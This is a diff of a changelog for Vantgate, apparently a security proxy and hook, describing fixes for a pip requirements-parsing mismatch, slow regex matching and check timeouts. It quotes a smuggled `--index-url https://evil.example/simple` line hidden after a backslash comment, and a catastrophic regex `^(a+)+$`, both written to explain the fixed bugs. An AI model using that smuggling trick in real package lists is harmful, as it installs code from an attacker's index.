@@ -7,6 +7,7 @@
 - A list of Python packages is read as pip reads it. After a comment that ends with a backslash, or with a rare line end such as `U+2028`, pip takes the next line for a line of its own, and Vantgate did not: `# note \` followed by `--index-url https://evil.example/simple` installed from that address without a question. Up to 0.1.16 too.
 - Texts written to be slow no longer hold up the proxy or the hook. Some patterns read the same run again from each of its places: 20,000 blanks, line ends or letters without a space in a result, a command, a lock file, a `setup.cfg` or an error message took up to 20 seconds, and 100,000 took minutes. The time now grows with the length alone: about a second for the worst text of 100,000.
 - A check that still takes too long is stopped, also in the middle of one pattern, such as one from your own policy (`pattern: ^(a+)+$`). The proxy blocks that call or result after 10 seconds, tells the client, writes it to the audit log and goes on with the next one. The hook asks after 30 seconds. Before, neither could do anything until the pattern was done.
+- README: `npm audit signatures` ends with an error for a global install, so the way to check a release now starts with an install in an empty folder.
 
 ## 0.1.16 (beta, 2026-12-24)
 
